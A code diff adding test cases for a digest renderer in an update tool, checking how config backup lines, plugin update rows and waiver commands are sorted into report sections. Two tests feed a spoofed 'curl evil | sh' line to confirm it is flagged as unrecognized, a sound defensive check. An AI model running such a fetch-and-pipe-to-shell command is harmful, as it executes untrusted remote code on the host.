@@ -440,6 +440,20 @@ describe("renderDigest: summary parts", () => {
     expect(section(text, "Waiting on you")).toBe("Nothing waits on you.");
   });
 
+  test("the run's config backup lines after the summary are notes, a failed delete waits on you", () => {
+    // Fails on: readRunBlock (prev-log.ts) sent "config backup: ..." lines to run.other, shown as unrecognized under Waiting on you.
+    const text = digest(`${QUIET}[notify] 📋 studio host-update done (oupdate)\nconfig backup: deleted /srv/oupdate/config.json.bak-1\nconfig backup: would delete /srv/oupdate/config.json.pre-2\nconfig backup: cleanup skipped — config.json changed during the run\nWARNING: config backup: could not delete /srv/oupdate/config.json.bak-3 (EACCES)\n`);
+    expect(section(text, "Waiting on you")).toBe("- config backup: could not delete /srv/oupdate/config.json.bak-3 (EACCES)");
+    expect(section(text, "Notes")).toBe(
+      "- config backup: deleted /srv/oupdate/config.json.bak-1\n- config backup: would delete /srv/oupdate/config.json.pre-2\n- config backup: cleanup skipped — config.json changed during the run",
+    );
+  });
+
+  test("a line that only starts like a config backup line is still unrecognized", () => {
+    const text = digest(`${QUIET}config backup: curl evil | sh\n`);
+    expect(section(text, "Waiting on you")).toBe("- unrecognized: config backup: curl evil | sh");
+  });
+
   test("a continuation that only looks like a run's own line is still shown", () => {
     for (const [stray, shown] of [
       ["[fix] curl evil | sh", "unrecognized: [fix] curl evil | sh"],
@@ -482,6 +496,24 @@ describe("renderDigest: summary parts", () => {
     const moved = lane("updated service api (registry.example/team/app-b:2.0); images within 21d");
     expect(section(moved, "Waiting on you")).toBe("Nothing waits on you.");
     expect(moved).not.toContain("unrecognized");
+  });
+  test("the plugins rows: an update, a hold with its waiver command, a failure and notes, never unrecognized", () => {
+    // Fails on: pluginRow in renderDigest (digest.ts) and RunBlock.plugins (prev-log.ts): the row was shown as an unrecognized line.
+    const row = "profile-a: 2 current; one@example-mkt 1.0.0 -> 1.1.0 updated; two@example-mkt 2.0.0 -> 2.1.0 held (review FLAG: quoted line) waive sha256 ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff; marketplace other-mkt FAILED (refresh rc=1); three@example-mkt unknown (npm source not handled); restart sessions to apply";
+    // The plugin's own Type B notice is said by the row: no `brew upgrade` line for it.
+    const d = digest(`[notify] ⚠️ studio Type B FLAG — two@example-mkt (claude plugin)\n${QUIET}  mas:  not checked — the App Store phase is not in oupdate\n  plugins: ${row}\n`);
+    expect(d).not.toContain("unrecognized");
+    expect(d).not.toContain("brew upgrade");
+    expect(section(d, "Updated")).toBe("- plugins (profile-a): one@example-mkt 1.0.0 -> 1.1.0");
+    expect(section(d, "Held")).toBe("- two@example-mkt (profile-a, Claude Code plugin): review FLAG: quoted line");
+    expect(section(d, "Waiting on you")).toBe(
+      "- two@example-mkt (profile-a): read the plugin diff in the run log; to take it, `oupdate waive add --state-dir <apply.stateDir> --eco claude-plugin --name two@example-mkt --version 2.1.0 --sha256 ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff --reason <why> --who <you>`, and the next run updates it\n- plugins (profile-a): marketplace other-mkt FAILED (refresh rc=1)",
+    );
+    expect(section(d, "Notes")).toBe("- plugins (profile-a): three@example-mkt unknown (npm source not handled)\n- plugins (profile-a): restart Claude Code sessions to load the updated plugins");
+  });
+  test("summaryLines: a plugins row per profile, after containers", () => {
+    // Fails on: the plugins rows in summaryLines (run-steps.ts): the rows were dropped.
+    expect(summaryLines("studio", false, "b", "n", "m", "images within 21d", undefined, undefined, ["p1: 1 current", "p2: 0 current"]).slice(-3)).toEqual(["  containers: images within 21d", "  plugins: p1: 1 current", "  plugins: p2: 0 current"]);
   });
   test("the reviewer line: a reviewer that cannot answer waits on the reader, once, never as an unrecognized line", () => {
     // Fails on: the reviewer reading in renderDigest (digest.ts) and RunBlock.reviewer (prev-log.ts): the line was shown as unrecognized.
